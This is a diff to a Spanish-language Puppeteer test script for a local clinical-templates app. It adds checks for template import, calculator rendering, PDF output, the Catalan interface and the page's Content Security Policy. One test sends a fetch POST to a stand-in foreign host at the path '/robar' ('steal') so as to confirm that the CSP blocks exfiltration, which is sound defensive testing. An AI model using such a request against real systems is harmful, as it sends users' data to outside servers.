@@ -25,6 +25,9 @@ const navegador = await puppeteer.launch({ executablePath: chrome, headless: "ne
 const pg = await navegador.newPage();
 const errores = [];
 pg.on("pageerror", (e) => errores.push(e.message));
+// Bloqueos de la política de seguridad (CSP) en la página o en las calculadoras.
+const bloqueosCSP = [];
+pg.on("console", (m) => /Content Security Policy/i.test(m.text()) && bloqueosCSP.push(m.text().slice(0, 160)));
 await pg.setViewport({ width: 1300, height: 900 });
 await pg.goto(pathToFileURL(archivo).href);
 await espera(2500);
@@ -221,6 +224,16 @@ if (!sinDatos) {
   ok(await ev(() => /corrector en red/.test(document.getElementById("toast")?.textContent || "")), "Avisa de que la copia pedía un corrector en red");
   await clic('[data-a="sec"][data-c="comp"]');
   ok(await ev(() => /100% Local/.test(document.getElementById("app").textContent) && !/LanguageTool/.test(document.getElementById("app").textContent)), "El corrector sigue siendo local tras importar");
+  // Importar una plantilla que está en la papelera: no se duplica
+  await clic('[data-a="sec"][data-c="tpl"]');
+  const enPap = await ev(() => { const b = document.querySelector('#sidebody details [data-a="open"]'); return { id: b.dataset.id, titulo: b.textContent }; });
+  await clic(`#sidebody [data-a="open"][data-id="${enPap.id}"]`);
+  await clic('[data-a="del"]');
+  await clic('[data-a="sec"][data-c="cfg"]');
+  await ev((c) => { const t = document.getElementById("bk"); t.value = c; document.querySelector('[data-a="imp"]')?.click(); }, JSON.stringify({ app: "plantillas-clinicas", plantillas: [{ id: enPap.id, title: enPap.titulo, text: "Importada" }] }));
+  await espera(800);
+  await clic('[data-a="sec"][data-c="tpl"]');
+  ok(await ev((id) => document.querySelectorAll(`#sidebody [data-a="open"][data-id="${id}"]`).length === 1 && !document.querySelector('[data-a="tpap"]'), enPap.id), "Importar una plantilla que estaba en la papelera la saca de la papelera");
 }
 
 // 3. Notas: autocompletado de fármacos
@@ -264,6 +277,20 @@ await pg.keyboard.press("Escape");
 console.log("Calculadoras");
 await clic('[data-a="sec"][data-c="calc"]');
 ok(await ev(() => document.querySelectorAll("#sidebody .rw").length > 0), "Hay calculadoras en la lista");
+await espera(1500);
+const marco = pg.frames().find((f) => f !== pg.mainFrame());
+const textoCalc = marco ? await marco.evaluate(() => document.body?.innerText || "").catch(() => "") : "";
+ok(/PHQ-9/.test(textoCalc) && textoCalc.length > 500, "La calculadora carga y se muestra dentro de su marco", `${textoCalc.length} caracteres`);
+const pdf = marco
+  ? await marco
+      .evaluate(() => {
+        const doc = new window.jspdf.jsPDF();
+        doc.text("Prueba", 10, 10);
+        return doc.output("blob").size;
+      })
+      .catch((e) => String(e))
+  : 0;
+ok(typeof pdf === "number" && pdf > 1000, "La calculadora puede generar PDF", String(pdf));
 
 // 6. Configuración
 console.log("Configuración");
@@ -277,8 +304,30 @@ ok(await ev((v) => document.body.textContent.includes(v), verTitulo), "El histor
 console.log("Idioma");
 await clic('[data-a="uilang"][data-c="ca"]');
 ok(await ev(() => /Configuració|Plantilles/.test(document.body.textContent)), "La interfaz cambia a catalán");
+await clic('[data-a="sec"][data-c="comp"]');
+ok(await ev(() => /Enganxa o carrega una plantilla/.test(document.getElementById("app").textContent)), "Redactar: la explicación está en catalán");
+await clic('[data-a="sec"][data-c="cfg"]');
+await espera(800);
+ok(await ev(() => /castellà/.test(document.getElementById("qvdicst")?.textContent || "") && /Llista de medicaments/.test(document.getElementById("medlist")?.getAttribute("aria-label") || "")), "Configuración: estado de diccionarios y etiquetas en catalán");
 await clic('[data-a="uilang"][data-c="es"]');
 
+ok(await ev(() => !!document.querySelector('meta[http-equiv="Content-Security-Policy"]')), "La página tiene política de seguridad (CSP)");
+ok(bloqueosCSP.length === 0, "La política de seguridad no bloquea nada de la app", bloqueosCSP.join(" | "));
+ok(
+  await ev(async () => {
+    let bloqueado = false;
+    const vigia = (e) => /servidor-ajeno/.test(e.blockedURI) && (bloqueado = true);
+    document.addEventListener("securitypolicyviolation", vigia);
+    try {
+      await fetch("https://servidor-ajeno.example/robar", { method: "POST", body: "x" });
+    } catch {}
+    await new Promise((r) => setTimeout(r, 100));
+    document.removeEventListener("securitypolicyviolation", vigia);
+    return bloqueado;
+  }),
+  "La política de seguridad impide enviar datos a un servidor ajeno",
+);
+bloqueosCSP.splice(0); // el bloqueo anterior es intencionado
 ok(errores.length === 0, "Sin errores de JavaScript", errores.join(" | "));
 await navegador.close();
 console.log(fallos ? `\n✗ ${fallos} prueba(s) fallida(s)` : "\n✓ Todo correcto");
